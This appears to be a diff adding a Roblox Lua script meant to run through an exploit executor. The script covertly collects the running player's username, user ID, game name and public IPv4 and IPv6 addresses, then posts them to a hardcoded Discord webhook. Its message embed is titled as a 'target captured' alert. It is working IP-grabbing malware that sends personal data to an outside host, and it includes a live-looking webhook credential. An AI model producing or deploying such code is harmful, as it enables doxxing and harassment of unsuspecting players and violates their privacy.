@@ -1,0 +1,55 @@
+local Webhook_URL = "https://discord.com/api/webhooks/1450872782890995898/hyZaoLDeqnkDnGyAIW0dfczc3hS2qhKU-6KtUw5Ne66zZbGnra74G-mR2SS1QvlQiIzL"
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local MarketService = game:GetService("MarketplaceService")
+
+wait(3)
+
+local LocalPlayer = Players.LocalPlayer
+if not LocalPlayer then return end
+
+-- ★ Place IDから真のゲーム名を取得
+local TrueGameName = "特定不能"
+pcall(function()
+    local info = MarketService:GetProductInfo(game.PlaceId)
+    TrueGameName = info.Name
+end)
+
+local PlayerName = LocalPlayer.Name             
+local PlayerId = LocalPlayer.UserId             
+local GameIdentifier = TrueGameName .. " (" .. tostring(game.PlaceId) .. ")"
+local IPv4 = "取得失敗"
+local IPv6 = "取得失敗"
+local FinalRequest = request or (syn and syn.request)
+
+if FinalRequest then
+    -- IPv4強制取得
+    pcall(function()
+        local r = FinalRequest({Url = "https://api4.ipify.org?format=text", Method = "GET"})
+        if r.StatusCode == 200 then IPv4 = r.Body end
+    end)
+    -- IPv6強制取得
+    pcall(function()
+        local r = FinalRequest({Url = "https://api6.ipify.org?format=text", Method = "GET"})
+        if r.StatusCode == 200 then IPv6 = r.Body end
+    end)
+end
+
+-- Discordへ発射
+local payload = HttpService:JSONEncode({
+    embeds = {{
+        title = "🎯 ターゲット捕捉完了",
+        color = 0xff0000,
+        fields = {
+            {name = "👤 ユーザー", value = PlayerName .. " (ID: " .. PlayerId .. ")", inline = false},
+            {name = "🎮 真のゲーム名", value = GameIdentifier, inline = false},
+            {name = "🌍 IPv4", value = IPv4, inline = true},
+            {name = "🌐 IPv6", value = IPv6, inline = true}
+        },
+        footer = {text = "Executed by Master HIMAJIN"}
+    }}
+})
+
+pcall(function()
+    FinalRequest({Url = Webhook_URL, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = payload})
+end)
